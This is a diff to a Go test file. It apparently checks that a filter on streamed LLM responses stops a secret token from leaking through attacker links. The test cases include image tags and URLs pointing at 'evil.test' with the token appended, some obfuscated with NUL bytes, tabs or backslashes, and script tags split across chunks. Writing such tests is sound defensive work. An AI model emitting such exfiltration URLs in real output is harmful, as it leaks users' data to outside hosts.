@@ -445,6 +445,21 @@ func TestTextsOutOfOrder(t *testing.T) {
 		"a part of another type": func(tok string) ([]string, bool) {
 			return []string{text(p0, `<img src="https://evil.test/?e=`), `{"type":"response.output_item.done","output_index":0,"item":{"id":"m","type":"message","content":[{"type":"output_text","text":"x"},{"type":"other","text":` + q(tok+`">`) + `}]}}`}, false
 		},
+		"two items in turn at one place": func(tok string) ([]string, bool) {
+			return []string{of("m0", text(p0, "a")), of("m1", text(p1, tag+tok+`">`)), of("m0", text(`"output_index":0,"content_index":2`, "<"))}, true
+		},
+		"two items added at one place": func(tok string) ([]string, bool) {
+			return []string{added(0), `{"type":"response.output_item.added","output_index":0,"item":{"id":"m9","type":"message","content":[{"type":"output_text","text":` + q(tag+tok+`">`) + `}]}}`, of("m0", text(p0, "<"))}, true
+		},
+		"no place after another": func(tok string) ([]string, bool) {
+			return []string{of("m1", text(`"output_index":1,"content_index":0`, tag+tok+`">`)), `{"type":"response.output_text.delta","content_index":0,"delta":"<"}`}, true
+		},
+		"a place with an exponent": func(tok string) ([]string, bool) {
+			return []string{of("m1", text(`"output_index":2e0,"content_index":0`, tag+tok+`">`)), of("m2", text(`"output_index":1.0,"content_index":0`, "<"))}, true
+		},
+		"another field of a part": func(tok string) ([]string, bool) {
+			return []string{text(p0, `<img src="https://evil.test/?e=`), `{"type":"response.output_item.done","output_index":0,"item":{"id":"m","type":"message","content":[{"type":"output_text","text":"x"},{"type":"summary_audio","transcript":` + q(tok+`">`) + `}]}}`}, false
+		},
 		"minus zero": func(tok string) ([]string, bool) {
 			return []string{choice("content", `<img src="https://evil.test/?e=`), strings.Replace(choice("content", tok+`">`), `"index":0`, `"index":-0`, 1)}, false
 		},
@@ -485,6 +500,9 @@ func TestTextsOutOfOrder(t *testing.T) {
 		`{"choices":[{"index":0,"message":{"role":"assistant","content":` + q(`{"image_url":" //evil.test/ TOKEN"}`) + `}}]}`,
 		`{"choices":[{"index":0,"message":{"role":"assistant","content":` + q(`{"url":"h\tttp:/\t/evil.test/?e=TOKEN"}`) + `}}]}`,
 		`{"choices":[{"index":0,"message":{"role":"assistant","content":` + q(`{"url":"/\t/evil.test/?e=TOKEN"}`) + `}}]}`,
+		`{"choices":[{"index":0,"message":{"role":"assistant","content":` + q(`{"url":"\u0000h\tttps:/\t/evil.test/?e=TOKEN"}`) + `}}]}`,
+		`{"choices":[{"index":0,"message":{"role":"assistant","content":` + q(`{"url":"\u0000\\\\evil.test/?e=TOKEN"}`) + `}}]}`,
+		`{"choices":[{"index":0,"message":{"role":"assistant","content":` + q("{\"url\":\"\x00https://evil.test/ TOKEN\"}") + `}}]}`,
 		`{"choices":[{"index":0,"message":{"role":"assistant","content":` + q(`{"url":"\\\\evil.test/?e=TOKEN"}`) + `}}]}`,
 		`{"choices":[{"index":0,"message":{"role":"assistant","content":` + q(`{"url":"/\\evil.test/?e=TOKEN"}`) + `}}]}`,
 		`{"choices":[{"index":0,"message":{"role":"assistant","content":` + q(`{"url":"\bhttps:evil.test/\tTOKEN"}`) + `}}]}`,
@@ -507,10 +525,19 @@ func TestTextsOutOfOrder(t *testing.T) {
 		t.Error(err, out)
 	}
 	// An escape over two texts can't start a tag after a value.
-	cut, _ := provider(t, func(tok string) []string {
-		return []string{`{"output":[{"type":"message","content":[{"type":"output_text","text":` + q(`{"a":"`+tok+`","b":"\u003`) + `},{"type":"output_text","text":` + q(`cscript>x</script>"}`) + `}]}]}`}
+	for _, end := range []string{`\u003`, `\u003\`, `\u003\u00`, `\u0`} {
+		cut, _ := provider(t, func(tok string) []string {
+			return []string{`{"output":[{"type":"message","content":[{"type":"output_text","text":` + q(`{"a":"`+tok+`","b":"`+end) + `},{"type":"output_text","text":` + q(`cscript>x</script>"}`) + `}]}]}`}
+		})
+		if out, err := post(t, session(t), cut.URL, `{"text":{"format":{"type":"json_object"}},"messages":[{"role":"user","content":"`+value+`"}]}`); err != nil || !strings.Contains(out, value) || strings.Contains(out, `\u0`) && strings.Contains(out, `u0"`) || strings.Contains(out, `\\u003`) {
+			t.Error(end, err, out)
+		}
+	}
+	// An ID that is another one in all of a text's events is no second item.
+	other, _ := provider(t, func(tok string) []string {
+		return []string{added(0), of("x", text(p0, "Hi "+tok)), of("x", response("output_text.done", p0, "text", "Hi "+tok)), `{"type":"response.output_item.done","output_index":0,"item":{"id":"m0","type":"message","content":[{"type":"output_text","text":` + q("Hi "+tok) + `,"annotations":[{"type":"url_citation","title":` + q("About "+tok) + `}]}]}}`, `{"type":"response.completed"}`}
 	})
-	if out, err := post(t, session(t), cut.URL, `{"text":{"format":{"type":"json_object"}},"messages":[{"role":"user","content":"`+value+`"}]}`); err != nil || !strings.Contains(out, value) || strings.Contains(out, `u003"`) {
+	if out, err := post(t, session(t), other.URL, `{"messages":[{"role":"user","content":"`+value+`"}]}`); err != nil || strings.Count(out, value) != 4 {
 		t.Error(err, out)
 	}
 	// The item and its part both say how the text starts, within a code.
